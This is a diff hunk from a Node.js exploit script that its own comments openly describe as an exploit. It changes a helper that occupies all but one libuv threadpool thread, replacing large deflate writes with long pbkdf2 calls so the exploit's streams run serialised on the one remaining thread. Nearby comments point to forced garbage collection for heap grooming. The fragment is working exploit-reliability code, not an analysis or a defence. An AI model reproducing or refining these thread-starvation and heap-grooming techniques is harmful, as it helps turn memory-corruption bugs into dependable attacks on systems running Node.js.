@@ -32,28 +32,22 @@ function monopolize() {
   return __monoPromise;
 }
 function monopolizeOnce() {
-  // Occupy NTHREADS-1 threads, each with ONE long-running deflate task: a single large
-  // INCOMPRESSIBLE write (random bytes) is one threadpool task with no inter-task gap, so
-  // the thread is held continuously for seconds. Re-fed small writes leave gaps between
-  // tasks that the exploit's streams can interleave into (fatal under a debugger's slower
-  // scheduling). Buffers are allocated once and reused; random content forces deflate to
-  // do maximal work per byte. Resolve only once every blocker has produced output (i.e.
-  // claimed a distinct thread). Exploit streams then serialize onto the remaining
-  // thread/arena.
+  // Occupy NTHREADS-1 threads, each with a long-running CPU-bound task that uses no
+  // memory: pbkdf2 with a large iteration count. (A deflate-pump needs a big
+  // incompressible buffer to hold the thread long enough, which trips the OOM killer;
+  // pbkdf2 holds the thread for ~a minute per call with negligible RSS.) Re-fed in the
+  // completion callback, so any inter-task gap occurs at most once per minute.
   const crypto = require('node:crypto');
   return new Promise((resolve) => {
-    let started = 0;
     const blockers = [];
     for (let i = 0; i < NTHREADS - 1; i++) {
-      const b = zlib.createDeflateRaw({ memLevel: 9, level: 9 });
-      b.on('data', () => {});            // consume output -> no backpressure stall
-      const buf = crypto.randomBytes(256 * 1024 * 1024);   // 256 MiB, incompressible
-      const pump = () => { b.write(buf, pump); };
-      b.resume();
-      b.once('data', () => { if (++started === NTHREADS - 1) resolve(blockers); });
+      const pump = () => crypto.pbkdf2(Buffer.alloc(32, i + 1), 'rl', 150_000_000, 64, 'sha512', pump);
       pump();
-      blockers.push(b);
+      blockers.push(true);
     }
+    // The blockers claim threads asynchronously; give the pool a moment to pick them up,
+    // then let the caller proceed (the exploit's streams queue onto the one free thread).
+    setTimeout(resolve, 800, blockers);
   });
 }
 // No --expose-gc: force major GC via V8 old-space allocation pressure. The d-stream
